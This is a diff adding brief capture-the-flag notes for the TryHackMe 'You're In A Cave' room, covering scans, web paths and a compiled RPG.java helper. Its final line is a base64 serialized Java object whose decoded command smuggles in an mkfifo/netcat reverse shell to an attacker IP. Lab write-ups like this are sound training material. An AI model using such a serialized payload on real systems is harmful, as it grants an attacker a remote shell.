@@ -1,0 +1,43 @@
+THM You're In A Cave:
+
+sudo /etc/hosts
+<AttackBoxIPv4_Address> cave.thm
+
+nmap -sV -sC -o -Pn -p- cave.thm
+
+80- Web Server
+2222 - ssh 
+3333 - dec-notes?
+
+
+Examine Port 3333
+
+Read out the Base 64 Examined Serializable Objects in Base64
+
+/search: 
+You can't see anything, the cave is very dark.
+
+/matches: 
+You find a box of matches, it gives enough fire for you to see that you're 
+in /home/cave/src.
+
+
+PayloadsAllTheThings GitHub: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XXE%20Injection
+
+===============================================================
+2020/08/28 11:07:09 Starting gobuster
+===============================================================
+/search (Status: 200)
+/attack (Status: 200)
+/lamp (Status: 200)
+/matches (Status: 200)
+/walk (Status: 200)
+
+------------------------------------------------------------------
+
+$ javac RPG.java
+$ java RPG
+abc: rO0ABXNyAAZBY3Rpb275vE3ugB8ZOwIAA0wAB2NvbW1hbmR0ABJMamF2YS9sYW5nL1N0cmluZztMAARuYW1lcQB+AAFMAAZvdXRwdXRxAH4AAXhwdABcdHJ5aW5nIjtybSAvdG1wL2Y7bWtmaWZvIC90bXAvZjtjYXQgL3RtcC9mfC9iaW4vc2ggLWkgMj4mMXxuYyAxMC42LjAuMTMxIDEyMzQgPi90bXAvZjtlY2hvICJ0AANhYmN0AAA=
+
+
+
